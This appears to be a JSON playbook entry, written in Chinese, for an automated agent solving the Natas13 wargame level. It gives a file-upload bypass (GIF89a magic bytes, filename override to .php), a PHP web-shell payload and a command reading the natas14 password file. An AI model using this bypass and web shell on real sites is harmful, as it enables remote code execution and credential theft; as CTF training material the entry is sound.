@@ -1,0 +1,31 @@
+{
+  "id": "web-natas13-image-upload-exec",
+  "category": "web-file-upload",
+  "title": "Natas13：GIF 魔数 + filename=.php 过 exif_imagetype，上传木马读 natas14",
+  "tags": [
+    "web",
+    "natas",
+    "上传",
+    "exif_imagetype",
+    "魔数",
+    "GIF89a",
+    "file upload"
+  ],
+  "triggers": [
+    "natas13",
+    "exif_imagetype",
+    "uploadedfile",
+    "only accept image"
+  ],
+  "skill": "file-upload-bypass",
+  "budget": 2,
+  "playbook": [
+    "源码：`$ext=pathinfo($fn, PATHINFO_EXTENSION)` 用 POST filename 的扩展名命名；`if(!exif_imagetype($tmp))` 拒绝非图片；filesize>1000 拒绝",
+    "`exif_imagetype` 认**任何**图片魔数（GIF/PNG/JPEG），不只是 JPEG；把内容写成 `GIF89a` + PHP 木马即可通过",
+    "POST：`filename=x.php`（覆盖隐藏的 .jpg），`uploadedfile` 内容 = `GIF89a<?php system($_GET['c']); ?>`（<1000B）→ 保存为 `upload/<random>.php`",
+    "GET `/upload/<random>.php?c=cat /etc/natas_webpass/natas14` 执行；在**一个 run_python 脚本**里完成上传+访问，正则取 32 位口令"
+  ],
+  "lesson": "natas13 用 exif_imagetype 校验但认所有图片魔数，且用 POST filename 的扩展名保存；GIF89a+PHP、filename=.php 即上传可执行木马读 natas14。",
+  "applicability": "授权 CTF/Natas 中 exif_imagetype 校验 + 用 POST filename 扩展名保存、可覆盖为 .php 的上传题。",
+  "status": "curated"
+}
